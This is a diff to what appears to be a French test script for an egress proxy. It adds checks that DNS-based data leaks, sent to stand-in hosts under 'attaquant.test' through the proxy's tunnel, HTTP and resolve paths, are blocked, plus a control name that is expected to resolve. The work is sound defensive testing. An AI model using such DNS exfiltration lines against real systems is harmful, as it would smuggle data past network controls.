@@ -152,6 +152,25 @@ if (role === "temoin") {
   resultats.resoudre_non_nomme = await http(
     "http://sortie:3128/resoudre?nom=ailleurs",
   );
+  // Escouade (#982) : la fuite d'une donnée par le DNS. Des noms absents de `SORTIE_HOTES`, sur des
+  // ports qu'aucune adresse de la liste n'ouvre, par chaque voie du mandataire : aucun ne doit arriver
+  // au faux DNS du banc. Puis le témoin, un nom admis que la composition ne connaît pas : il y arrive,
+  // ce qui montre que le faux DNS voit bien ce que `sortie` demande.
+  resultats.sortie_fuite_tunnel = await tunnel(
+    { host: "sortie", port: 3128 },
+    "fuite-tunnel.attaquant.test:443",
+  );
+  resultats.sortie_fuite_http = await http(
+    "http://fuite-http.attaquant.test/",
+    "http://sortie:3128",
+  );
+  resultats.sortie_fuite_resoudre = await http(
+    "http://sortie:3128/resoudre?nom=fuite-resoudre.attaquant.test",
+  );
+  resultats.sortie_temoin_dns = await tunnel(
+    { host: "sortie", port: 3128 },
+    "nomme.banc.test:443",
+  );
 
   // Le filtre du poste, avec l'environnement de ce conteneur (donc `SORTIE_URL` du vrai fichier), sous
   // une règle de plage, comme « tout autoriser » d'un collègue IA (#112) : il doit résoudre le nom, et
